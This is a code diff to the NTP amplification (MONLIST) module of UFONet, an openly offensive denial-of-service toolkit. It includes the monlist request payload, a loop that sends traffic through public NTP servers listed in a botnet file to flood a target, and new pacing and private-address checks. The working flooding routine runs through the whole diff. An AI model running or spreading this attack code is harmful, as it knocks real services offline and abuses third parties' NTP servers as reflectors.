@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core.mods._attack_common import AttackConfig, AttackError, resolve_target_ip
 from core._target import target_host_port
 import sys, random
 try:
@@ -26,7 +27,8 @@ ntp_file = "botnet/ntp.txt" # NTP servers IP list
 data = "\x1b\x00\x00\x00"+"\x00"*11*4 # NTP v3 Monlist 'magic' packet!
 
 # UFONet NTP Amplification (MONLIST) / [Port: 123]
-def monlistize(ip, rounds):
+def monlistize(ip, rounds, cfg=None):
+    cfg = cfg if cfg is not None else AttackConfig()
     n=0
     try: # (NTP) Amplification attack uses publically accessible NTP servers to flood a target with NTP response traffic
         with open(ntp_file) as f: # extract NTP servers from file
@@ -34,6 +36,7 @@ def monlistize(ip, rounds):
         f.close()
         p_num=0
         for x in range (0,int(rounds)):
+            cfg.pace()
             try:
                 n=n+1
                 print("[Info] [AI] [MONLIST] Breaking NTP 'parsec' ["+str(n)+"] and remaking space-time on it! -> [SLOWING!]")
@@ -51,23 +54,13 @@ def monlistize(ip, rounds):
         print("[Error] [AI] [MONLIST] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class MONLIST(object):
-    def attacking(self, target, rounds):
+    def attacking(self, target, rounds, config=None):
+        cfg = config if config is not None else AttackConfig()
         print("[Info] [AI] NTP Amplification (MONLIST) is ready to broke: [" , rounds, "parsecs ]")
         target = target_host_port(target)[0]
         try:
-            ip = socket.gethostbyname(target)
-        except Exception:
-            try:
-                import dns.resolver
-                r = dns.resolver.Resolver()
-                from core._dns_pool import random_resolvers; r.nameservers = random_resolvers(2)
-                url = urlparse(target)
-                a = r.resolve(url.netloc, "A") # A record
-                for rd in a:
-                    ip = str(rd)
-            except Exception:
-                ip = target
-        if ip == "127.0.0.1" or ip == "localhost":
-            print("[Info] [AI] [MONLIST] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
+            ip = resolve_target_ip(target, allow_private=cfg.allow_private)
+        except AttackError as _gate:
+            print("[Error] [AI] [MONLIST] " + str(_gate))
             return
-        monlistize(ip, rounds) # attack with MONLIST using threading
+        monlistize(ip, rounds, cfg) # attack with MONLIST using threading
